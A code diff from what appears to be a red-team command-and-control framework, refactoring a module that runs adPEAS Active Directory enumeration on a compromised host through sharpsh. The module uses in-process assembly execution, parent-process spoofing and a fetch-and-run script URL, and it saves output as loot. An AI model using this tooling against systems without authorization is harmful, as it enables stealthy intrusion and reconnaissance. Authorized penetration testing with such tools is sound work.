@@ -6,11 +6,10 @@ Two execution paths:
 - run_adpeas_cradle: via PowerShell cradle (in execution.py)
 """
 
-import base64
-
 from .base import (
     BaseOperation, save_loot_file,
     execute_assembly_inprocess, parse_process_params, resolve_ppid,
+    fmt_assembly,
 )
 
 
@@ -45,15 +44,15 @@ async def run_adpeas(op_id: str, session_id: str, params: dict):
     # Resolve process spoofing config
     proc_cfg = parse_process_params(params)
     ppid = await resolve_ppid(session, proc_cfg["ppid"])
-    op.log(f"Process config: {proc_cfg['process']} (PPID: {proc_cfg['ppid']} -> {ppid or 'none'})")
+    proc_args_str = " ".join(proc_cfg.get("process_args", []))
+    op.log_spoof(proc_cfg["process"], proc_args_str, proc_cfg["ppid"], ppid)
 
-    # Encode the PS command as base64 for sharpsh -e flag
+    # sharpsh args: -u <url> -c <command>
     invoke_cmd = "Invoke-adPEAS"
-    encoded_cmd = base64.b64encode(invoke_cmd.encode("utf-8")).decode("ascii")
-
-    # sharpsh args: -u <url> -e -c <base64_command>
-    arg_list = ["-u", script_url, "-e", "-c", encoded_cmd]
-    op.log(f"[*] execute-assembly --in-process -- sharpsh -u {script_url} -e -c <{invoke_cmd}>")
+    arg_list = ["-u", script_url, "-c", invoke_cmd]
+    sharpsh_display = f"-u {script_url} -c {invoke_cmd}"
+    adpeas_header = fmt_assembly("sharpsh", sharpsh_display, in_process=True)
+    op.log(f"[*] {adpeas_header}")
 
     try:
         result = await execute_assembly_inprocess(
@@ -80,11 +79,10 @@ async def run_adpeas(op_id: str, session_id: str, params: dict):
                 description="adPEAS AD enumeration via sharpsh",
                 size_bytes=len(output),
             )
-            op.log(f"adPEAS output collected ({len(output)} bytes)")
             display = output[:102400]
             if len(output) > 102400:
                 display += f"\n\n[... truncated, {len(output):,} bytes total — see Results for full output]"
-            op.log(display, level="output")
+            op.log_output(display, header=adpeas_header)
         else:
             op.log("adPEAS executed (no output)")
     except Exception as e:
